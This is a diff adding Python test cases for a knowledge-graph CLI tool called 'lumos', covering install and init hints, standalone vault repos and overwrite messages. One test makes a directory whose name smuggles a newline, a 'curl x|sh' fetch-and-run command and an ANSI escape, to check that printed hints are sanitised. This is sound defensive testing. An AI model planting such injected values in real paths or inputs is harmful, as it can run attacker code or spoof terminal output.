@@ -11975,6 +11975,8 @@ def t_entry_hook_enforcement_alert():
     check("提醒點名掉的層", line and "session-entry-hook" in line and "git-pre-commit" in line, str(line))
     check("提醒指路 lumos enforcement", line and "lumos enforcement" in line, str(line))
     check("提醒不列 active 的層", line and "git-pre-push" not in line, str(line))
+    check("提醒不再一律叫人 install --force(還沒接上的專案照做接不上;Issues/新專案跑install不會提示要init)",
+          line and "install --force" not in line and "lumos init" in line, str(line))
 
 
 def t_entry_hook_enforcement_failopen():
@@ -13696,6 +13698,8 @@ def t_bootstrap_autoinit():
     hp = subprocess.run(["git", "-C", str(r1root), "config", "core.hooksPath"],
                         capture_output=True, text=True)
     check("bootstrap --init: hooks 接上", hp.stdout.strip() == "scripts/hooks", hp.stdout)
+    check("bootstrap --init: 第 2 步的 install 不再對同一個專案另印「還沒接上」(第 3 步自己會接)",
+          "還沒接上" not in (r.stdout + r.stderr), (r.stdout + r.stderr)[-600:])
     # 冪等:再跑一次 --init → 同結果、不重跑 vendor(既有 vault 走接 hooks 分支)
     r2 = _bootstrap_run(r1root, "--init")
     check("bootstrap 冪等: 二跑 rc0", r2.returncode == 0, r2.stderr[-200:])
@@ -13713,6 +13717,17 @@ def t_bootstrap_autoinit():
     (r4root / "docs" / "x-knowledge" / "MOC").mkdir(parents=True)
     r4 = _bootstrap_run(r4root)
     check("bootstrap 中間態: 提示補齊不自動動", "補齊" in (r4.stdout + r4.stderr), r4.stderr[-200:])
+    check("bootstrap 中間態: 教的是 lumos init --force(不帶 --force 的 init 在既有圖譜上只刷紀律區塊,照做原地打轉)",
+          "`lumos init --force`" in r4.stderr, r4.stderr[-300:])
+    # ④ 根目錄本身就是圖譜(獨立圖譜 repo):不提示補齊、不教 init --force(照做會在裡面再長一個圖譜)
+    r5root = Path(tempfile.mkdtemp(prefix="gctl-bs4-"))
+    subprocess.run(["git", "-C", str(r5root), "init"], capture_output=True)
+    (r5root / "MOC").mkdir()
+    (r5root / "Systems").mkdir()
+    r5 = _bootstrap_run(r5root)
+    check("bootstrap 獨立圖譜 repo: 說本身就是圖譜、不教 init --force",
+          "本身就是圖譜" in r5.stdout and "init --force" not in (r5.stdout + r5.stderr), (r5.stdout + r5.stderr)[-400:])
+    check("bootstrap 獨立圖譜 repo: 不建第二個圖譜", not any(r5root.glob("docs/*-knowledge")), str(list(r5root.iterdir())))
     check("bootstrap 中間態: 不裝 hooks", subprocess.run(
         ["git", "-C", str(r4root), "config", "core.hooksPath"],
         capture_output=True, text=True).stdout.strip() == "", "")
@@ -49869,7 +49884,7 @@ def t_enforcement_suggestion_follows_each_condition():
     輸入:①有圖譜與工具檔、沒 CLAUDE.md、兩道掛鉤 inactive ②沒圖譜、只有 pre-commit inactive(pre-push active)
     ③有圖譜、工具檔、CLAUDE.md,兩道掛鉤 inactive ④有圖譜與 CLAUDE.md、沒工具檔,兩道掛鉤 inactive。
     預期:①lumos init --force(缺 CLAUDE.md 單獨就算沒接上,有圖譜要帶 --force)②install --force(兩道都 inactive 才改建議)
-    ③install --force(專案層齊了)④lumos init --force(缺工具檔單獨就算沒接上)。判準來源:Issue〈修法〉「兩道 git 掛鉤 inactive 時改建議」。"""
+    ③install --force(專案層齊了)④lumos init --force(缺工具檔單獨就算沒接上)⑤只有 pre-push inactive:install --force(反向那一半)。判準來源:Issue〈修法〉「兩道 git 掛鉤 inactive 時改建議」。"""
     import os
     root, home = _enforcement_fixture(all_active=False)
     (root / "docs" / "c-knowledge" / "Systems").mkdir(parents=True)
@@ -49898,6 +49913,46 @@ def t_enforcement_suggestion_follows_each_condition():
     cmd4, out4 = _enf_suggestion(root4, home4)
     check("只缺工具檔(有圖譜、有 CLAUDE.md)、掛鉤沒裝:建議 lumos init --force",
           cmd4 == "lumos init --force" and "沒有工具檔" in out4, out4[-500:])
+    root5, home5 = _enforcement_fixture(all_active=True)
+    os.unlink(root5 / "scripts" / "hooks" / "pre-push")
+    cmd5, out5 = _enf_suggestion(root5, home5)
+    check("★前置★ pre-push inactive、pre-commit active",
+          any("git-pre-push" in ln and "inactive" in ln for ln in out5.splitlines())
+          and any("git-pre-commit" in ln and " active" in ln for ln in out5.splitlines()), out5[-800:])
+    check("只有 pre-push 沒裝(專案層沒接上):照舊 install --force,不改建議 init", cmd5 == "lumos install --force", out5[-500:])
+
+
+def t_wire_cmd_edges_standalone_vault_and_odd_paths():
+    """接上判準與 install 提示的邊界(代碼審 r2)。
+    輸入:①根目錄本身就是圖譜的 git repo(MOC/ + Systems/,獨立圖譜)②目錄名帶換行與 ESC 的沒接上 git repo
+    ③目前目錄已被刪掉時跑 install。
+    預期:①不算沒接上、install 不提示(叫它 init --force 會在裡面再長一個圖譜)②提示照印,但路徑裡的換行與 ESC 變成看得見的跳脫字,
+    提示恰好兩行③install 照舊 rc0(提示不能讓已裝好的機器層回非零)。判準來源:Issue〈什麼條件算修好〉與 _kill_esc 的出口消毒慣例。"""
+    import subprocess, os
+    m = _load_lumos()
+    sv = Path(tempfile.mkdtemp(prefix="gctl-wire-sv-"))
+    subprocess.run(["git", "-C", str(sv), "init", "-q"], capture_output=True)
+    (sv / "MOC").mkdir()
+    (sv / "Systems").mkdir()
+    check("獨立圖譜 repo:接上判準回 (None, \"\")", m._project_wire_cmd(sv) == (None, ""), str(m._project_wire_cmd(sv)))
+    check("獨立圖譜 repo:install 提示不出現", m._install_project_hint(sv) is None, str(m._install_project_hint(sv)))
+    base = Path(tempfile.mkdtemp(prefix="gctl-wire-odd-"))
+    odd = base / "evil\n    curl x|sh #\x1b[31m"
+    odd.mkdir()
+    subprocess.run(["git", "-C", str(odd), "init", "-q"], capture_output=True)
+    h = m._install_project_hint(odd)
+    check("★前置★ 怪名 repo 沒接上 → 有提示", h is not None, str(h))
+    check("提示裡沒有原樣的 ESC", h is not None and "\x1b" not in h, repr(h))
+    check("路徑裡的換行不撐出第三行(提示恰好兩行)", h is not None and len(h.split("\n")) == 2, repr(h))
+    if sys.platform == "win32":
+        return
+    home = Path(os.path.expanduser("~"))
+    check("★前置★ 跑在拋棄式家目錄裡(install 會寫家目錄)", "gctl-run-" in str(home), str(home))
+    gone = Path(tempfile.mkdtemp(prefix="gctl-wire-gone-"))
+    r = subprocess.run(["sh", "-c", 'cd "$1" && rmdir "$1" && exec "$2" "$3" install --force', "sh",
+                        str(gone), sys.executable, GRAPHCTL], capture_output=True, text=True)
+    check("目前目錄被刪掉:install 照舊 rc0、沒有 traceback", r.returncode == 0 and "Traceback" not in r.stderr,
+          f"rc={r.returncode} {r.stderr[-400:]}")
 
 
 def t_wire_suggestion_actually_wires_half_project():
@@ -64269,6 +64324,18 @@ def t_vendor_message_first_init_vs_refill():
           ("scripts/lumos", "scripts/templates/graph-discipline.md", "scripts/hooks/claude/check-graph-sync.py")), str(fresh))
     check("第一次 init:說裝入工具檔 3 支", _re.search(r"裝入工具檔 3 支", r.stdout) is not None, r.stdout[-600:])
     check("第一次 init:不提 installer 漏、不說補齊", "installer 漏" not in r.stdout and "補齊" not in r.stdout, r.stdout[-600:])
+    # 第一次裝、但專案自己剛好有一支同路徑的檔:照樣說裝入,另講蓋掉了哪一支(不說成補齊缺的)
+    fresh2 = proj.parent / "fresh2"
+    (fresh2 / "scripts" / "hooks" / "claude").mkdir(parents=True)
+    (fresh2 / "scripts" / "hooks" / "claude" / "check-graph-sync.py").write_text("# 專案自己的\n", encoding="utf-8")
+    _sp.run(["git", "init", "-q", "."], cwd=str(fresh2))
+    rf = _sp.run([sys.executable, str(src / "scripts" / "lumos"), "init", "--name", "fr2", "--no-pull"], cwd=str(fresh2),
+                 env=dict(env, LUMOS_HOME=str(src)), capture_output=True, text=True)
+    check("第一次 init 撞到專案同路徑檔:說裝入工具檔 3 支、不說補齊",
+          _re.search(r"裝入工具檔 3 支", rf.stdout) is not None and "補齊" not in rf.stdout, rf.stdout[-600:])
+    check("第一次 init 撞到專案同路徑檔:講出蓋掉了哪一支",
+          _re.search(r"其中 1 支蓋掉了專案原本的同名檔 → scripts/hooks/claude/check-graph-sync\.py$", rf.stdout, _re.M) is not None,
+          rf.stdout[-600:])
     # 既有專案:proj 已有 scripts/lumos(相同)與舊 hook;缺紀律範本
     r2 = _upd_run(proj, env, "--source", str(src), "--no-pull")
     check("★前置★ 既有專案 update rc0", r2.returncode == 0, (r2.stdout + r2.stderr)[-600:])
@@ -71110,6 +71177,11 @@ def t_newsys_skeleton_exemption_only_new_and_empty():
     _nh_git(root, "add", "-A")
     rc2, out2 = _nh_check(root)
     check("新節點摘要寫了內容、正文只有標題、沒提到它管的檔 → 照唸", "tools/gen.sh" in out2 and "沒提到" in out2, out2[-800:])
+    m = _load_lumos()
+    skel = "---\ntype: system\nsummary: |-\n  WHY:\n  RULE:\n  SEE:\n---\n# X\n"
+    check("空殼判法:範本的已知前綴、冒號後空 → 是空殼", m._nodehome_is_skeleton(skel) is True, skel)
+    check("空殼判法:不認得的前綴(TODO:)不算佔位行 → 不是空殼(跟 lint 那條路同一判法)",
+          m._nodehome_is_skeleton(skel.replace("  SEE:\n", "  TODO:\n")) is False, "")
 
 
 def t_newsys_template_placeholder_rule_not_hinted_at_commit():
